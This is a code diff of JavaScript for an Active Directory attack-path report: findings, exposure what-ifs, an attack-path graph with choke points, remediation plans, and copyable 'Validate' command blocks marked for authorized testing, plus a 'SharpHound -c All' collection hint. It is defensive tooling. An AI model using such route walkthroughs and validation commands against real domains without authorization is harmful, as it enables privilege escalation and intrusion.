+    case "Unconstrained": return "Disable unconstrained delegation on "+a+" (use constrained or resource-based delegation).";
+    case "ConstrainedDeleg": return "Restrict what "+a+" may delegate to on "+b+".";
+    case "Reaches": return "Restrict which networks can reach "+b+".";
+    case "ExecutesAs": return "Fix the vulnerable endpoint in "+a+", and run it under an account with only the rights it needs.";
+  }
+  return "Remove this relationship.";
+}
+function edgeCmd(e,cmd){return e&&e.type==="MemberOf"?"":cmdBlock(cmd);}  // membership: nothing to run
+function cmdBlock(cmd,label){
+  var lines=String(cmd||"").split("\n"), notes=[], run=[];
+  lines.forEach(function(l){var t=l.trim();if(!t)return;
+    if(t.charAt(0)==="#")notes.push(t.replace(/^#\s*/,""));else run.push(t);});
+  if(!notes.length&&!run.length)return "";
+  var h='<div class="lab">'+esc(label||"Validate")+' <span class="muted" style="text-transform:none;letter-spacing:0;font-weight:400">(authorized testing only)</span></div>';
+  notes.forEach(function(n){h+='<div class="muted small">'+esc(n)+'</div>';});
+  run.forEach(function(c){h+='<div class="cmd"><code>'+esc(c)+'</code><button type="button" data-copy="'+esc(c)+'">copy</button></div>';});
+  return h;
+}
+function edgeById(id){for(var i=0;i<G.edges.length;i++)if(G.edges[i].id===id)return G.edges[i];return null;}
+function nodeById(id){for(var i=0;i<G.nodes.length;i++)if(G.nodes[i].id===id)return G.nodes[i];return null;}
+function edgeFor(s){for(var i=0;i<G.edges.length;i++){var e=G.edges[i];
+  if(e.from===s.from&&e.to===s.to&&e.type===s.type&&(e.detail||"")===(s.detail||""))return e;}return null;}
+function routeLinks(list){return list.map(function(i){return '<a href="#" data-route="'+i+'">Route '+(i+1)+'</a>';}).join(", ");}
+function tokens(s){var out=[];String(s||"").split(/\s*(?:→|,)\s*/).forEach(function(t){
+  t=t.trim();if(!t)return;var a=t.indexOf("@"),b=a>=0?t.indexOf("@",a+1):-1;
+  if(b>0){out.push(t.slice(0,b));out.push(t.slice(b+1));}else out.push(t);});
+  return out.map(function(x){return x.toUpperCase();});}
+function findingsFor(ids){var want=ids.map(function(x){return String(x).toUpperCase();});
+  return D.findings.filter(function(f){var tk=tokens(f.affected);
+    (f.evidence||[]).forEach(function(e){tk=tk.concat(tokens(e.object));});
+    return want.some(function(w){return tk.indexOf(w)>=0;});}).sort(bySev);}
+function relatedFindings(ids){var fs=findingsFor(ids);
+  if(!fs.length)return '<div class="lab">Related findings</div><p class="muted small">None directly on this item.</p>';
+  return '<div class="lab">Related findings ('+fs.length+')</div><ul class="flist">'+fs.slice(0,8).map(function(f){
+    return '<li>'+pill(f.severity)+' <a href="#" data-find="'+esc(f.id)+'">'+esc(f.title)+'</a></li>';}).join("")+'</ul>';}
+function copyText(t,btn){
+  function done(){var o=btn.textContent;btn.textContent="copied ✓";setTimeout(function(){btn.textContent=o;},1300);}
+  if(navigator.clipboard&&navigator.clipboard.writeText){navigator.clipboard.writeText(t).then(done,fallback);}else fallback();
+  function fallback(){var ta=document.createElement("textarea");ta.value=t;ta.style.position="fixed";ta.style.opacity="0";
+    document.body.appendChild(ta);ta.select();try{document.execCommand("copy");done();}catch(x){}document.body.removeChild(ta);}
+}
+
+// ── Header + tabs ───────────────────────────────────────────────────────────
+(function(){
+  var m=D.meta;
+  $("hmeta").innerHTML="Domain <b>"+esc(m.domain)+"</b> · DC "+esc(m.dc)+" · "+esc(m.generated)+" · "+plural(m.total,"finding");
+  var h="";SEV.forEach(function(s){var n=m.counts[s]||0;if(!n)return;
+    h+='<div class="tile"><b style="color:'+SEVC[s]+'">'+n+'</b><span>'+s+'</span></div>';});
+  $("tiles").innerHTML=h;
+})();
+function show(v){
+  // Deep links: #findings/<id> opens one finding, #quickwins lists the Quick Wins.
+  var m=/^findings\/([0-9a-f]{12})$/.exec(v||"");
+  if(m&&typeof openFinding==="function"){F.sev="ALL";F.q="";F.qw=false;F.st="ALL";F.open={};F.open[m[1]]=true;
+    syncFilterUI();renderFindings();v="findings";
+    setTimeout(function(){var tr=document.querySelector('#ftab tr[data-fid="'+m[1]+'"]');if(tr)tr.scrollIntoView({block:"start"});},30);}
+  else if(v==="quickwins"){F.qw=true;F.sev="ALL";F.st="ALL";F.q="";syncFilterUI();renderFindings();v="findings";}
+  if(VIEWS.indexOf(v)<0)v=D.default_view||"overview";
+  each("nav.tabs button",function(b){b.classList.toggle("active",b.getAttribute("data-view")===v);});
+  VIEWS.forEach(function(x){$("v-"+x).classList.toggle("active",x===v);});
+  if(v==="paths")drawGraph();
+}
+each("nav.tabs button",function(b){b.onclick=function(){var v=b.getAttribute("data-view");
+  if(location.hash==="#"+v)show(v);else location.hash=v;};});
+window.addEventListener("hashchange",function(){show(location.hash.slice(1));});
+
+// ── Overview ────────────────────────────────────────────────────────────────
+function xItem(c,i,kind){
+  var right=kind==="plan"?(c.users_after===0?'<span class="xn" style="color:var(--green)">→ 0 left</span>':'<span class="xn">→ '+fmt(c.users_after)+' left</span>')
+    :'<span class="xn">−'+fmt(c.users_cut_off)+' users</span>';
+  return '<li'+(c.xi!=null?' data-xi="'+c.xi+'"':'')+'>'+(c.xi!=null?'<button type="button" class="xtog" data-xcut="'+c.xi+'">✂ Apply</button>':'')
+    +'<div class="xf">'+(kind==="plan"?'<b>'+(i+1)+'.</b> ':'')+esc(c.fix)+(c.effort?' '+effBadge(c.effort):'')+'<div class="muted small">'+esc(c.effect||"")+'</div></div>'+right+'</li>';
+}
+function crackedCard(){
+  if(!CK||!X||!XG)return "";
+  var h='<div class="card ck" id="ckcard"><div class="lab">If cracked · one password away</div><p>'+esc(CK.summary)+'</p>';
+  if(CK.accounts.length){h+='<ul class="cklist">'+CK.accounts.map(function(a,i){
+      return '<li data-ck="'+i+'"><button type="button" class="xtog" data-crack="'+i+'">🔓 Assume cracked</button><div><b>'+esc(a.account)+'</b> '
+        +(a.tier0?'is Tier-0 itself':'reaches the target in '+plural(a.hops,"step"))
+        +(a.after_plan?' <span class="tag amber">still open after the plan</span>':'')
+        +'<div class="muted small">'+esc(a.facts.join(", ").replace(/^p/,"P"))+'. Ticket: '+esc(a.requested_by)+'.</div><div class="small">Fix: '+esc(a.fix)+'</div></div></li>';}).join("")+'</ul>';
+    if(CK.total>CK.accounts.length)h+='<p class="muted small">+'+(CK.total-CK.accounts.length)+' more in the JSON.</p>';}
+  return h+'<p class="muted small">Not counted as exposure: the directory doesn&#39;t say whether a password is weak. Assume one cracked and watch the number above.</p></div>';
+}
+function historyCard(){
+  var H=D.history||[];if(!H.length)return "";
+  var W=520,T=190,L=44,R=30,B=34,P=28,n=H.length,x=function(i){return n===1?(L+W-R)/2:L+P+i*(W-L-R-P)/(n-1);},
+    y=function(p){return 24+(100-p)*(T-24-B)/100;},step=Math.max(1,Math.ceil(n/6));
+  var h='<div class="card" id="histcard" style="margin:16px 0"><div class="lab">Exposure over time</div><svg class="hist" viewBox="0 0 '+W+' '+T+'" role="img" aria-label="Exposed users per collection">';
+  [0,50,100].forEach(function(p){h+='<line x1="'+L+'" x2="'+(W-R)+'" y1="'+y(p)+'" y2="'+y(p)+'" stroke="#27272c"/><text x="'+(L-8)+'" y="'+(y(p)+4)+'" text-anchor="end">'+p+'%</text>';});
+  h+='<polyline fill="none" stroke="#E4002B" stroke-width="3" points="'+H.map(function(r,i){return x(i).toFixed(1)+","+y(r.percent).toFixed(1);}).join(" ")+'"/>';
+  H.forEach(function(r,i){var last=i===n-1,show=last||(i%step===0&&n-1-i>=step/2);
+    h+='<circle cx="'+x(i).toFixed(1)+'" cy="'+y(r.percent).toFixed(1)+'" r="4.5" fill="'+(r.percent?"#ff2d52":"#3fae6a")+'"><title>'+esc(r.date)+': '+fmt(r.users_exposed)+' of '+fmt(r.users_total)+'</title></circle>';
+    if(show)h+='<text class="v" x="'+x(i).toFixed(1)+'" y="'+(y(r.percent)-11).toFixed(1)+'" text-anchor="middle">'+fmt(r.users_exposed)+'</text><text x="'+x(i).toFixed(1)+'" y="'+(T-10)+'" text-anchor="middle">'+esc(r.date.slice(0,n>1?7:10))+'</text>';});
+  return h+'</svg><p class="muted small">Exposed users per collection. The history file keeps counts and dates only.</p></div>';
+}
+function exposureCard(){
+  if(!X||!XG)return "";
+  var goal=(X.targets||["Tier-0"]).join(", "),h='<div class="xcard" id="xcard"><div class="lab">Domain exposure · live what-if</div>'
+    +'<div class="xhead"><span class="xnum" id="xnum">'+fmt(X.users_exposed)+'</span><span class="xof">of <b>'+fmt(X.users_total)+'</b> users (<b id="xpct">'+X.percent+'%</b>) can reach <b>'+esc(goal)+'</b></span></div>'
+    +'<div class="xbar"><i id="xbarfill"></i></div><div class="xstill" id="xstill"></div><div class="xgrid">';
+  var pl=X.plan;
+  h+='<div><div class="lab">Fewest changes to reach 0%</div>';
+  if(pl&&pl.changes.length){h+='<p class="muted small">'+(pl.changes.length===1?'This one change cuts off every user.':'These '+pl.changes.length+' changes, made together, cut off every user.')+' Apply them one by one and watch the number.</p><ul class="xlist">'
+    +pl.changes.map(function(c,i){return xItem(c,i,"plan");}).join("")+'</ul>'
+    +'<div class="xactions"><button type="button" class="btn" data-xall="1">✂ Apply all '+pl.changes.length+'</button>';}
+  else{h+='<p class="muted small">'+esc(X.plan_note||(X.users_exposed?"":"Nothing to fix: no user has a route."))+'</p><div class="xactions">';}
+  h+='<button type="button" class="btn" id="xreset" data-xreset="1" style="display:none">↺ Reset</button><span class="muted small" id="xcuts"></span></div></div>';
+  h+='<div><div class="lab">Biggest single fixes</div>';
+  if(X.top_fixes&&X.top_fixes.length)h+='<p class="muted small">Each one on its own, ranked by users cut off.</p><ul class="xlist">'+X.top_fixes.map(function(c,i){return xItem(c,i,"top");}).join("")+'</ul>';
+  else if(X.users_exposed)h+='<p class="muted small">No single change cuts anyone off: every exposed user has more than one route. Use the plan.</p>';
+  h+='<p class="muted small">Want to try any other relationship? Open <a href="#paths">Attack Paths</a>, click it, and press ✂ Cut.</p></div></div>'
+    +'<details class="xmore"><summary>What this number counts</summary><p class="muted small">Enabled users, not Tier-0 accounts. A user is exposed when a route leads from them, or from a group every user is in, to '+esc(goal)+'. Modeled: '
+    +esc((X.modeled||[]).join("; "))+'.</p><p class="muted small">Not modeled: '+esc((X.not_modeled||[]).join("; "))+'.</p></details></div>';
+  return h;
+}
+function quickWinsCard(){
+  if(!D.findings.length||D.findings[0].effort==null)return "";
+  var qw=D.findings.filter(function(f){return f.quick_win;}).sort(function(a,b){return (a.quick_win_rank||0)-(b.quick_win_rank||0);});
+  var h='<div class="card qwcard" id="qwcard"><div class="lab">Quick wins · critical and easy to fix</div>';
+  if(!qw.length)return h+'<p class="muted small">No Critical or High finding is a Low-effort fix. Start with the exposure plan below.</p></div>';
+  h+='<p class="muted small">Critical or High severity, and a Low-effort fix. Best first: the most users cut off from Tier-0.</p><ol class="qwlist">';
+  qw.slice(0,5).forEach(function(f){
+    h+='<li><a href="#" data-find="'+esc(f.id)+'"><b>'+esc(f.title)+'</b></a> '+pill(f.severity)+' '+effBadge(f.effort)+' '+stBadge(stOf(f).status)
+      +'<div class="muted small">'+esc(f.why_critical||"")+'</div><div class="small">Do: '+esc(firstFix(f))+'</div></li>';});
+  return h+'</ol>'+(qw.length>5?'<a href="#" class="small" data-qwall="1">All '+qw.length+' Quick Wins →</a>':'<a href="#" class="small" data-qwall="1">Track them in Findings →</a>')+'</div>';
+}
+(function(){
+  var m=D.meta,h=quickWinsCard()+exposureCard()+crackedCard()+historyCard()+'<div class="grid">';
+  h+='<div class="card"><div class="lab">Risk summary</div><table>';
+  SEV.forEach(function(s){h+='<tr><td>'+pill(s)+'</td><td>'+(m.counts[s]||0)+'</td></tr>';});
+  h+='</table>';
+  if(m.warnings&&m.warnings.length){h+='<div class="lab">Import warnings</div><ul>';
+    m.warnings.forEach(function(w){h+='<li class="muted">⚠️ '+esc(w)+'</li>';});h+='</ul>';}
+  h+='<div class="lab">Sources</div><div class="muted">'+esc((m.sources||[]).join(", ")||"—")+'</div></div>';
+  h+='<div class="card"><div class="lab">Attack paths</div>';
+  if(D.paths.length){
+    var chokes=G.edges.filter(function(e){return e.choke;}).length;
+    var starts=uniq(D.paths.map(function(p){return short(p.start);}));
+    h+='<h3>'+plural(D.paths.length,"route")+' from '+esc(starts.join(", "))+' to the target</h3>'
+      +'<p class="muted">Shortest: '+plural(D.paths[0].hops,"step")+'. '
+      +(chokes?'<span class="red">'+plural(chokes,"choke point")+'</span> — '+(chokes===1?'one fix breaks':'fixing any one breaks')+' every route.':'No single fix breaks every route.')+'</p>'
+      +'<a class="btn" href="#paths">Explore the attack paths →</a>';
+  }else h+='<p class="muted">No attack path found from the chosen foothold. Provide --owned, or collect session and local-admin data (SharpHound -c All).</p>';
+  h+='</div>';
+  h+='<div class="card"><div class="lab">Top exposures</div><table>';
+  D.findings.slice().sort(bySev).slice(0,8).forEach(function(f){
+    h+='<tr><td>'+pill(f.severity)+'</td><td><a href="#" data-find="'+esc(f.id)+'">'+esc(f.title)+'</a></td></tr>';});
+  h+='</table></div>';
+  h+='<div class="card"><div class="lab">MITRE ATT&amp;CK coverage</div><table><tr><th>Technique</th><th class="hm">Name</th><th>Max</th><th>#</th></tr>';
+  (D.mitre||[]).forEach(function(t){h+='<tr><td><a href="https://attack.mitre.org/techniques/'+t.id.replace(".","/")+'/" target="_blank" rel="noopener">'+t.id+'</a></td>'
+    +'<td class="hm">'+esc(t.name)+'</td><td>'+pill(t.max_severity)+'</td><td>'+t.count+'</td></tr>';});
+  h+='</table></div></div>';
+  $("v-overview").innerHTML=h;
+})();
+
+// ── Attack paths ────────────────────────────────────────────────────────────
+(function(){
+  if(!G.nodes.length){$("v-paths").innerHTML='<div class="card"><h2>Attack paths</h2><p class="muted">No attack path was computed for this run. Provide a foothold with --owned USER@DOMAIN, or collect session and local-admin data (SharpHound -c All).</p></div>';return;}
+  $("v-paths").innerHTML='<div class="phead"><div><h2>Attack paths</h2><div class="psum" id="psum"></div></div>'+(XG?'<span class="xmini" id="xmini"></span>':'')+'<div class="chips" id="routes"></div></div>'
+    +'<div class="gwrap" id="gbox"><svg id="gsvg" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Attack path graph"></svg></div>'
+    +'<div class="legend"><span><i class="sq start"></i>Foothold</span><span><i class="sq goal"></i>Target</span>'
+    +'<span><i class="ln"></i>Selected route</span><span><i class="ln choke"></i>'+(PL.length?'✂ Selected fix':'✂ Choke point')+'</span>'
+    +'<span><i class="ln dash"></i>Inferred step</span><span>Click any node or relationship to inspect it</span></div>'
+    +'<div class="pgrid"><div class="card" id="walk"></div><div class="side"><div class="card" id="inspect"></div><div class="card" id="fix"></div></div></div>';
+  $("gsvg").addEventListener("click",function(){if(S.edge!==null||S.node!==null){S.edge=null;S.node=null;renderPaths();}});
+})();
+
+function renderPaths(){if(!G.nodes.length)return;renderRoutes();renderSummary();drawGraph();renderWalk();renderInspector();renderFix();}
+function renderRoutes(){
+  var h='<button type="button" class="chip'+(S.route<0?' on':'')+'" data-route="-1">All routes</button>';
+  D.paths.forEach(function(p,i){h+='<button type="button" class="chip'+(S.route===i?' on':'')+'" data-route="'+i+'">Route '+(i+1)+' · '
+    +plural(p.hops,"step")+(p.inferred_steps?' · inferred':'')+'</button>';});
+  $("routes").innerHTML=h;
+}
+function renderSummary(){
+  var starts=uniq(D.paths.map(function(p){return short(p.start);}));
+  var goals=uniq(D.paths.map(function(p){return short(p.goal);}));
+  var chokes=G.edges.filter(function(e){return e.choke;}).length;
+  $("psum").innerHTML=plural(D.paths.length,"route")+' from <b>'+esc(starts.join(", "))+'</b> to <b>'+esc(goals.join(", "))+'</b>'
+    +' · shortest '+plural(D.paths[0].hops,"step")+' · '
+    +(chokes?'<span class="red">'+plural(chokes,"choke point")+'</span>':'no single choke point');
+}
+function marker(id,col){return '<marker id="'+id+'" viewBox="0 0 10 10" refX="8.5" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" fill="'+col+'"/></marker>';}
+function drawGraph(){
+  var box=$("gbox"),svg=$("gsvg");if(!box||!svg||!G.nodes.length)return;
+  var W=box.clientWidth;if(!W)return;             // hidden: drawn when shown
+  var cols={},maxD=0,maxR=0,P={},nW,nH=54,svgW,svgH,rowH,top,r=S.route;
+  G.nodes.forEach(function(n){(cols[n.depth]=cols[n.depth]||[]).push(n);if(n.depth>maxD)maxD=n.depth;});
+  // Left-to-right when every column fits at a readable width; otherwise top-to-bottom.
+  var V=W<(maxD+1)*236+24;
+  Object.keys(cols).forEach(function(d){
+    cols[d].sort(function(a,b){return (Math.min.apply(null,a.paths)-Math.min.apply(null,b.paths))||(a.id<b.id?-1:a.id>b.id?1:0);});
+    if(cols[d].length>maxR)maxR=cols[d].length;});
+  if(!V){
+    var ncol=maxD+1,colW=Math.max(236,(W-24)/ncol);rowH=112;top=42;
+    nW=Math.min(212,colW-100);svgW=Math.max(W-2,Math.ceil(ncol*colW)+24);svgH=top+maxR*rowH+6;
+    Object.keys(cols).forEach(function(d){var L=cols[d],off=(maxR-L.length)*rowH/2;
+      L.forEach(function(n,i){var cx=12+d*colW+colW/2,cy=top+off+i*rowH+rowH/2-8;
+        P[n.id]={x:cx-nW/2,y:cy-nH/2,cx:cx,cy:cy};});});
+  }else{
+    rowH=134;top=34;svgW=W-2;svgH=top+(maxD+1)*rowH-40;
+    nW=Math.min(220,(svgW-16)/maxR-12);
+    Object.keys(cols).forEach(function(d){var L=cols[d],slot=(svgW-16)/L.length;
+      L.forEach(function(n,i){var cx=8+slot*i+slot/2,cy=top+d*rowH+nH/2;
+        P[n.id]={x:cx-nW/2,y:cy-nH/2,cx:cx,cy:cy};});});
+  }
+  var fan={};G.edges.forEach(function(e){fan[e.from]=(fan[e.from]||0)+1;});
+  var h='<defs>'+marker("m-dim","#4c4c56")+marker("m-on","#C09A3C")+marker("m-choke","#E4002B")+'</defs>';
+  G.edges.forEach(function(e){
+    var a=P[e.from],b=P[e.to];if(!a||!b)return;
+    var x1,y1,x2,y2,c1x,c1y,c2x,c2y;
+    if(!V){x1=a.x+nW;y1=a.cy;x2=b.x-3;y2=b.cy;var dx=Math.max(48,Math.abs(x2-x1)/2);c1x=x1+dx;c1y=y1;c2x=x2-dx;c2y=y2;}
+    else{x1=a.cx;y1=a.y+nH;x2=b.cx;y2=b.y-3;var dy=Math.max(36,Math.abs(y2-y1)/2);c1x=x1;c1y=y1+dy;c2x=x2;c2y=y2-dy;}
+    var d="M"+x1.toFixed(1)+","+y1.toFixed(1)+" C"+c1x.toFixed(1)+","+c1y.toFixed(1)+" "+c2x.toFixed(1)+","+c2y.toFixed(1)+" "+x2.toFixed(1)+","+y2.toFixed(1);
+    var on=r<0||e.paths.indexOf(r)>=0,cut=isCut(e);
+    var cls="edge"+(on?" on":" dim")+(cut?" choke":"")+(e.xi!=null&&XC[e.xi]?" wcut":"")+(e.trust==="inferred"?" inferred":"")+(e.kind==="reachability"?" reach":"")+(S.edge===e.id?" sel":"");
+    var mk=cut?"m-choke":(on?"m-on":"m-dim");
+    var t=fan[e.from]>1?0.64:0.5,u=1-t,k0=u*u*u,k1=3*u*u*t,k2=3*u*t*t,k3=t*t*t;
+    var mx=k0*x1+k1*c1x+k2*c2x+k3*x2,my=k0*y1+k1*c1y+k2*c2y+k3*y2;
+    var lab=(e.xi!=null&&XC[e.xi]?"✕ ":(cut?"✂ ":(e.kept?"🔒 ":"")))+edgeLabel(e)+(e.trust==="inferred"?" (inferred)":"");
+    var pw=Math.round(lab.length*6.5+18),ph=21;
+    h+='<g class="'+cls+'" data-edge="'+e.id+'" tabindex="0" role="button" aria-label="'+esc(short(e.from)+" "+edgeLabel(e)+" "+short(e.to))+'">'
+      +'<path class="line" d="'+d+'" marker-end="url(#'+mk+')"/><path class="flow" d="'+d+'"/><path class="hit" d="'+d+'"/>'
+      +'<g class="pill" transform="translate('+(mx-pw/2).toFixed(1)+','+(my-ph/2).toFixed(1)+')"><rect width="'+pw+'" height="'+ph+'" rx="10.5"/>'
+      +'<text x="'+(pw/2)+'" y="14.5" text-anchor="middle">'+esc(lab)+'</text></g></g>';
+  });
+  G.nodes.forEach(function(n){
+    var p=P[n.id],on=r<0||n.paths.indexOf(r)>=0;
+    var cls="node "+n.kind+(on?"":" dim")+(S.node===n.id?" sel":"");
+    var avail=nW-58,cw=7.9,lbl=n.label,maxc=Math.max(4,Math.floor(avail*1.3/cw));
+    if(lbl.length>maxc)lbl=lbl.slice(0,maxc-1)+"…";
+    var fit=lbl.length*cw>avail?' textLength="'+avail.toFixed(0)+'" lengthAdjust="spacingAndGlyphs"':'';
+    h+='<g class="'+cls+'" data-node="'+esc(n.id)+'" tabindex="0" role="button" aria-label="'+esc(TYPE[n.otype]+" "+n.id)+'">'
+      +(n.kind!=="mid"?'<text class="badge" x="'+(p.x+3).toFixed(1)+'" y="'+(p.y-8).toFixed(1)+'">'+(n.kind==="start"?"FOOTHOLD":"TARGET")+'</text>':'')
+      +'<rect class="box" x="'+p.x.toFixed(1)+'" y="'+p.y.toFixed(1)+'" width="'+nW.toFixed(1)+'" height="'+nH+'" rx="12"/>'
+      +'<circle class="icbg" cx="'+(p.x+25).toFixed(1)+'" cy="'+p.cy.toFixed(1)+'" r="16"/>'
+      +'<text class="ic" x="'+(p.x+25).toFixed(1)+'" y="'+(p.cy+5.5).toFixed(1)+'" text-anchor="middle">'+(ICON[n.otype]||"🔑")+'</text>'
+      +'<text class="lbl" x="'+(p.x+49).toFixed(1)+'" y="'+(p.cy-2).toFixed(1)+'"'+fit+'>'+esc(lbl)+'</text>'
+      +'<text class="sub" x="'+(p.x+49).toFixed(1)+'" y="'+(p.cy+14).toFixed(1)+'">'+esc(TYPE[n.otype]||"Principal")+'</text></g>';
+  });
+  svg.setAttribute("viewBox","0 0 "+svgW+" "+svgH);svg.setAttribute("width",svgW);svg.setAttribute("height",svgH);
+  svg.innerHTML=h;
+  each("#gsvg [data-edge]",function(el){
+    el.onclick=function(ev){ev.stopPropagation();S.edge=+el.getAttribute("data-edge");S.node=null;renderPaths();};
+    el.onkeydown=function(ev){if(ev.key==="Enter"||ev.key===" "){ev.preventDefault();el.onclick(ev);}};});
+  each("#gsvg [data-node]",function(el){
+    el.onclick=function(ev){ev.stopPropagation();S.node=el.getAttribute("data-node");S.edge=null;renderPaths();};
+    el.onkeydown=function(ev){if(ev.key==="Enter"||ev.key===" "){ev.preventDefault();el.onclick(ev);}};});
+}
+function renderWalk(){
+  var el=$("walk"),r=S.route;
+  if(!D.paths.length){el.innerHTML='<p class="muted">No attack route found.</p>';return;}
+  if(r<0){
+    el.innerHTML='<div class="lab">All routes</div><h3>'+plural(D.paths.length,"route")+' to the target</h3>'
+      +D.paths.map(function(p,i){return '<div class="rcard"><b>Route '+(i+1)+'</b> · '+plural(p.hops,"step")+' · '
+        +esc(short(p.start))+' <span class="arrow">→</span> '+esc(short(p.goal))
+        +(p.inferred_steps?' · <span class="amber">'+p.inferred_steps+' inferred</span>':'')
+        +'<div class="muted small">'+esc(p.rationale||"")+'</div><a href="#" data-route="'+i+'">Walk through this route →</a></div>';}).join("");
+    return;}
+  var p=D.paths[r];
+  var h='<div class="lab">Route '+(r+1)+' — step by step</div><h3>'+esc(short(p.start))+' <span class="arrow">→</span> '+esc(short(p.goal))+'</h3>'
+    +'<p class="muted small">'+plural(p.hops,"step")+' · '+(p.validated_steps?esc(p.rationale):(p.inferred_steps?p.inferred_steps+' inferred step(s) need an extra action to work':'every step is a relationship observed in the data'))+'</p><ol class="steps">';
+  p.steps.forEach(function(s,i){var e=edgeFor(s),cmd=(p.commands||[])[i]||"";
+    h+='<li class="step'+(e&&S.edge===e.id?' sel':'')+'"'+(e?' data-edge-sel="'+e.id+'"':'')+'>'
+      +'<div class="stop"><span class="num">'+(i+1)+'</span><span><b>'+esc(short(s.from))+'</b> <span class="rel">'+esc(e?edgeLabel(e):s.type)+'</span> <b>'+esc(short(s.to))+'</b></span>'
+      +(e&&e.choke?'<span class="tag t-choke">✂ choke point</span>':'')+trustTag(s.trust)+'</div>'
+      +'<p>'+(e?explain(e):esc(s.detail||""))+'</p>'+edgeCmd(e,cmd)+'</li>';});
+  h+='</ol><div class="reached">🎯 Target reached: <b>'+esc(p.goal)+'</b></div>'
+    +'<p class="muted small"><b>Why this ranks #'+(r+1)+':</b> '+esc(p.rationale||"")+'</p>';
+  el.innerHTML=h;
+}
+function renderInspector(){
+  var el=$("inspect");
+  var e=S.edge!==null?edgeById(S.edge):null, n=S.node!==null?nodeById(S.node):null;
+  if(e){
+    el.innerHTML='<div class="lab">Relationship</div><h3>'+esc(short(e.from))+' <span class="arrow">→</span> '+esc(short(e.to))+'</h3>'
+      +'<div><span class="tag t-rel">'+esc(edgeLabel(e))+'</span><span class="tag">'+(e.trust==="inferred"?"inferred":"observed")+'</span>'
+      +(e.choke?'<span class="tag t-choke">✂ choke point</span>':'')+'</div>'
+      +'<p>'+explain(e)+'</p>'
+      +(e.trust==="inferred"?'<p class="muted small">Inferred: the data makes this step possible, but it needs an extra action (coercion, relay, delegation abuse or a GPO refresh) to work.</p>':'')
+      +edgeCmd(e,e.command)
+      +'<div class="lab">Remediation impact</div><p>'+(e.choke?'<b class="red">✂ Choke point.</b> Removing this relationship breaks every route shown.'
+        :(e.alt?'Another route remains if only this is fixed.':'Not analysed for this run.'))
+      +(e.kept?' 🔒 Marked as required (<code>--keep</code>): the remediation options leave it in place.':'')+'</p>'
+      +'<div class="lab">Fix</div><p>'+esc(fixText(e))+'</p>'
+      +(e.xi!=null&&XG?'<div class="xactions"><button type="button" class="xtog'+(XC[e.xi]?' on':'')+'" data-xcut="'+e.xi+'">'+(XC[e.xi]?'↺ Restore':'✂ Cut (what-if)')+'</button>'
+        +'<span class="muted small">Exposure now: <b>'+fmt(xState().n)+'</b> users ('+pct(xState().n)+'%)</span></div>':'')
+      +'<div class="lab">On routes</div><p>'+routeLinks(e.paths)+'</p>'+relatedFindings([e.from,e.to]);
+    return;}
+  if(n){
+    var role=n.kind==="start"?"Foothold — where the routes begin.":(n.kind==="goal"?"Target — the asset these routes reach.":"Stepping stone on the way to the target.");
+    el.innerHTML='<div class="lab">'+esc(TYPE[n.otype]||"Principal")+'</div><h3>'+(ICON[n.otype]||"")+' '+esc(n.id)+'</h3>'
+      +'<p class="muted">'+role+'</p><div class="lab">On routes</div><p>'+routeLinks(n.paths)+'</p>'+relatedFindings([n.id]);
+    return;}
+  el.innerHTML='<div class="lab">Inspector</div><p class="muted">Click any node or relationship in the graph to see what it means, how to validate it, and how to fix it.</p>';
+}
+function changeItem(c){var e=edgeOf(c);
+  return '<li>'+(e?'<a href="#" data-edge-sel="'+e.id+'">'+esc(c.fix)+'</a>':esc(c.fix)+' <span class="muted small">(on a route not drawn here)</span>')
+    +'<div class="eff">'+esc(c.effect)+(c.note?' <span class="muted">'+esc(c.note)+'</span>':'')+'</div></li>';}
+function planMeta(p){var m=p.memberships_removed;
+  return plural(p.changes.length,"change")+' · '+(m?'removes '+plural(m,"group membership"):'no one leaves a group');}
+function renderFix(){
+  if(PL.length){
+    var k=Math.min(S.plan,PL.length-1),p=PL[k],n=p.changes.length;
+    var h='<div class="lab">Remediation</div><h3>✂ '+(k===0?'Fix this first':esc(p.title))+'</h3>'
+      +'<p class="muted small">'+(n===1?'This one change breaks':'These '+n+' changes together break')
+      +' every route in the imported graph, including any not drawn here.</p><ol class="fixes">'+p.changes.map(changeItem).join("")+'</ol>';
+    if(PL.length>1){h+='<div class="lab">Compare options</div><div class="opts">'
+      +PL.map(function(q,i){return '<button type="button" class="opt'+(i===k?' on':'')+'" data-plan="'+i+'"><b>Option '+(i+1)+' · '+esc(q.title)+'</b>'
+        +'<span>'+planMeta(q)+'</span><span>'+esc(q.summary)+'</span></button>';}).join("")+'</div>';}
+    if(D.keep&&D.keep.length)h+='<p class="muted small">🔒 Kept as required: '+esc(D.keep.join(", "))+'</p>';
+    h+='<p class="muted small">Someone needs this access for their job? Mark it as required with <code>--keep "SRC-&gt;DST"</code> and HorusEye plans around it.</p>';
+    $("fix").innerHTML=h;return;}
+  var chokes=G.edges.filter(function(e){return e.choke;}),others=G.edges.filter(function(e){return !e.choke;});
+  var h='<div class="lab">Remediation</div><h3>✂ Fix this first</h3>';
+  if(chokes.length){h+='<p class="muted small">'+(chokes.length===1?'This one change breaks':'Any one of these changes breaks')+' every route shown:</p><ol class="fixes">'
+    +chokes.map(function(e){return '<li><a href="#" data-edge-sel="'+e.id+'">'+esc(fixText(e))+'</a></li>';}).join("")+'</ol>';}
+  else h+='<p class="muted small">No single change breaks every route. Work through the fixes below, starting with Route 1.</p>';
+  if(others.length){h+='<div class="lab">Also on these routes</div><p class="muted small">Each closes a route, but another route stays open:</p><ul class="fixes">'
+    +others.map(function(e){return '<li><a href="#" data-edge-sel="'+e.id+'">'+esc(fixText(e))+'</a></li>';}).join("")+'</ul>';}
+  $("fix").innerHTML=h;
+}
+
+// ── Findings ────────────────────────────────────────────────────────────────
+var EFF={Low:0,Medium:1,High:2};
+(function(){
+  var hasQW=D.findings.some(function(f){return f.quick_win;});
+  var h='<h2>Findings</h2><div class="controls"><span class="fbtn active" data-sev="ALL">All</span>'
+    +(hasQW?'<span class="fbtn" data-qwf="1">Quick Wins</span>':'');
+  SEV.forEach(function(s){if(D.meta.counts[s])h+='<span class="fbtn" data-sev="'+s+'">'+s+'</span>';});
+  h+='<select id="fst" aria-label="Filter by status"><option value="ALL">Any status</option>'
+    +STATUSES.map(function(k){return '<option value="'+k+'">'+SLABEL[k]+'</option>';}).join("")+'</select>'
+    +'<input id="fq" type="search" placeholder="Search title, affected object or rule…" aria-label="Search findings"></div>'
